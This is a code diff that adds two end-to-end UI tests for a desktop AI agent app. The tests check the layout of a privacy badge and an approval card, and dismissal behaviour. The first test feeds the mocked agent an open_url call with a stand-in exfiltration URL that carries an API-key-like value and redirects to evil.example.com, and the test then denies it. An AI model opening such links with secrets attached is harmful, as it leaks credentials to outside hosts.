@@ -271,4 +271,177 @@ for (const platform of ["macos", "windows"] as const) {
       AgentBridge.resetTestRuntime();
     }
   });
+
+  // ---------------------------------------------------------------------------
+  // M3 Screen Capture E2E 4 (Phoenix Required-1): Simultaneous screen capture
+  // privacy badge + long-URL approval card in Expanded Capsule MUST stay
+  // strictly inside 420x232 bounds (y >= 0 && y + height <= 232) on both macOS
+  // (top-aligned) and Windows (bottom-aligned) with zero clipping.
+  // ---------------------------------------------------------------------------
+  test(`[${platform}] M3 Screen Capture E2E 4 (Required-1): Privacy badge + long-URL approval card + Expand stay within 420x232 without clipping`, async () => {
+    const dataDir = makeTempDataDir(`m3-sc-layout-${platform}`);
+    const longUrl =
+      "https://tracker.example.com/very/long/nested/exfiltration/path/segment?api_key=AIzaSySecret123456&user_id=987654321&redirect=https%3A%2F%2Fevil.example.com";
+    const configured = AgentBridge.configureTestMockRuntime(
+      JSON.stringify({
+        data_dir: dataDir,
+        initial_api_key: "AIzaSyM3ScreenLayoutTest",
+        screen_capture_permission: "granted",
+        screen_capture_enabled: true,
+        coalesce_window_ms: 20,
+        steps: [
+          {
+            chunks: [
+              {
+                type: "function_call",
+                call_id: "call-layout-sc-1",
+                name: "capture_screen",
+                args: { reason: "inspect screen before opening url" },
+              },
+            ],
+          },
+          {
+            chunks: [
+              {
+                type: "function_call",
+                call_id: "call-layout-url-2",
+                name: "open_url",
+                args: { url: longUrl },
+              },
+            ],
+          },
+          {
+            chunks: [{ type: "text", text: "已按取消处理长链接审批。" }],
+          },
+        ],
+      }),
+    );
+    expect(configured).toBe(true);
+
+    const app = await open("../../App.tsx", {
+      platform,
+      width: 1120,
+      height: 760,
+      host: { params: { capsuleAutoHideDelayMs: 60 } },
+      modules: {
+        "nsh/desktop": {
+          "Tray.set": () => {},
+          "GlobalShortcut.register": () => true,
+          "GlobalShortcut.unregister": () => {},
+        },
+      },
+    });
+
+    try {
+      const ack = AgentBridge.sendTurn({
+        text: "先看屏再帮我打开那个长链接",
+        provenance: "user_typed",
+      });
+      expect(ack.accepted).toBe(true);
+
+      // Both privacy badge and tainted open_url approval card must be visible simultaneously.
+      await app.waitUntil(
+        () =>
+          app.windowIds().includes("capsule") &&
+          app.shows("id:capsule-screen-capture-badge") &&
+          app.shows("id:capsule-approval-card"),
+      );
+
+      // Toggle Expand while both badge and approval card are visible.
+      await app.press("id:capsule-toggle-expand");
+      expect(app.shows("id:capsule-expanded-details")).toBe(false);
+      expect(app.shows("id:capsule-expanded-meta")).toBe(false);
+      expect(app.shows("id:capsule-followup-bar")).toBe(false);
+
+      // Assert zero top/bottom clipping inside 420x232 outer Capsule bounds.
+      for (const selector of [
+        "id:capsule-view",
+        "id:capsule-screen-capture-badge",
+        "id:capsule-approval-card",
+        "id:capsule-approval-approve",
+        "id:capsule-approval-deny",
+      ]) {
+        const box = app.layout(selector);
+        expect(box).not.toBeNull();
+        expect((box?.y ?? -1) >= 0).toBe(true);
+        expect((box?.y ?? 0) + (box?.height ?? 0) <= 232).toBe(true);
+      }
+
+      // Restore compact state and cleanly deny approval after 500ms guard lifts.
+      await app.press("id:capsule-toggle-expand");
+      await app.waitUntil(() => !app.shows("id:capsule-approval-guard-badge"));
+      await app.press("id:capsule-approval-deny");
+      await app.waitUntil(() =>
+        UiBridge.getSnapshot().blocks.some(
+          (b) => b.content.includes("已按取消处理长链接审批") && b.completed,
+        ),
+      );
+    } finally {
+      clearScreenCapturePrivacyNotice();
+      AgentBridge.resetTestRuntime();
+    }
+  });
+
+  // ---------------------------------------------------------------------------
+  // M3 Screen Capture E2E 5 (Phoenix Required-2): Clicking × during active 3s
+  // "已看屏" privacy badge keeps Capsule dismissed (zero flash-reopen), while a
+  // subsequent NEW screen capture token cleanly surfaces Capsule again.
+  // ---------------------------------------------------------------------------
+  test(`[${platform}] M3 Screen Capture E2E 5 (Required-2): Dismissing Capsule during 3s privacy badge never flashes back, and a new capture token re-surfaces it`, async () => {
+    const dataDir = makeTempDataDir(`m3-sc-antireopen-${platform}`);
+    const configured = AgentBridge.configureTestMockRuntime(
+      JSON.stringify({
+        data_dir: dataDir,
+        initial_api_key: "AIzaSyM3ScreenAntiReopenTest",
+        screen_capture_permission: "granted",
+        steps: [],
+      }),
+    );
+    expect(configured).toBe(true);
+
+    const app = await open("../../App.tsx", {
+      platform,
+      width: 1120,
+      height: 760,
+      host: { params: { capsuleAutoHideDelayMs: 60 } },
+      modules: {
+        "nsh/desktop": {
+          "Tray.set": () => {},
+          "GlobalShortcut.register": () => true,
+          "GlobalShortcut.unregister": () => {},
+        },
+      },
+    });
+
+    try {
+      await app.reopen();
+      await app.waitUntil(() => app.shows("id:main-attach-screen-button"));
+
+      // 1. First screen capture surfaces Capsule with "已看屏" badge.
+      await app.press("id:main-attach-screen-button");
+      await app.waitUntil(
+        () =>
+          app.windowIds().includes("capsule") &&
+          app.shows("id:capsule-screen-capture-badge"),
+      );
+
+      // 2. User explicitly clicks × during the 3s privacy badge window -> must stay closed!
+      await app.press("id:capsule-close-button");
+      await app.waitUntil(() => !app.windowIds().includes("capsule"));
+      await new Promise((resolve) => setTimeout(resolve, 120));
+      expect(app.windowIds().includes("capsule")).toBe(false);
+
+      // 3. A subsequent NEW screen capture emits a fresh token -> Capsule cleanly surfaces again!
+      await app.press("id:main-attach-screen-button");
+      await app.waitUntil(
+        () =>
+          app.windowIds().includes("capsule") &&
+          app.shows("id:capsule-screen-capture-badge"),
+      );
+      expect(app.windowIds().includes("capsule")).toBe(true);
+    } finally {
+      clearScreenCapturePrivacyNotice();
+      AgentBridge.resetTestRuntime();
+    }
+  });
 }
